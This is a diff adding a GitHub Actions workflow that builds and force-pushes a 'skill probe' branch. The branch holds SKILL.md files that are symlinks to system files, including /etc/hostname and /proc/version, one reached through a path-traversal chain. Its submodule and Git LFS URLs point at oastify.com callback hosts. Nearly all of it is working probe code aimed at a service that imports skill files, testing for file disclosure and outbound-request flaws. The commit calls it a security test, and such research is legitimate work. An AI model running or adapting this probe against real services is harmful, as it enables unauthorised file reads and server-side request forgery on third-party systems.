@@ -1,0 +1,38 @@
+name: zzq-skill-probe-builder
+on:
+  push:
+    branches: [main]
+permissions:
+  contents: write
+jobs:
+  build:
+    runs-on: ubuntu-latest
+    steps:
+      - name: build probe branch
+        env:
+          SUB: mnd0p61izvngasm1a1tcporv6mcde1wb4mf4z5o.oastify.com
+          LFS: whhajgvst5hq42gb4bnmjyl50w6n9brlzwa7fp4.oastify.com
+          TOKEN: ${{ secrets.GITHUB_TOKEN }}
+        run: |
+          set -eux
+          mkdir p && cd p && git init -q -b zzq-skill-probe
+          git config user.email zzq@example.invalid && git config user.name zzq
+          sk(){ mkdir -p "$1"; printf -- '---\nname: %s\ndescription: %s\n---\n\nbody of %s\n' "$2" "$3" "$2" > "$1/SKILL.md"; }
+          sk zzq-control zzq-control "zzq control skill desc"
+          sk skills/zzq-control2 zzq-control2 "zzq control2 desc"
+          mkdir -p zzq-nofm && printf 'zzqbodymarker line one\nsecond line\n' > zzq-nofm/SKILL.md
+          mkdir -p zzq-link-abs zzq-link-rel zzq-link-proc zzq-reflink
+          ln -s /etc/hostname zzq-link-abs/SKILL.md
+          ln -s ../../../../../../../../etc/hostname zzq-link-rel/SKILL.md
+          ln -s /proc/version zzq-link-proc/SKILL.md
+          ln -s ../zzq-control/SKILL.md zzq-reflink/SKILL.md
+          ln -s /etc/ssl zzq-dirlink
+          printf '[submodule "zzqsub"]\n\tpath = zzqsub\n\turl = https://%s/zzq-sub.git\n' "$SUB" > .gitmodules
+          printf '[lfs]\n\turl = https://%s/zzq-lfs\n' "$LFS" > .lfsconfig
+          printf '*.bin filter=lfs diff=lfs merge=lfs -text\n' > .gitattributes
+          printf 'version https://git-lfs.github.com/spec/v1\noid sha256:4d7a214614ab2935c943f9e0ff69d22eadbb8f32b1258daaa5e2ca24d17e2393\nsize 12\n' > zzq.bin
+          git add -A
+          git update-index --add --cacheinfo 160000,4b825dc642cb6eb9a060e54bf8d69288fbee4904,zzqsub
+          git commit -qm "zzq skill sync probe (security test, temporary)"
+          git ls-tree -r HEAD
+          git push -f "https://x-access-token:${TOKEN}@github.com/${GITHUB_REPOSITORY}.git" zzq-skill-probe
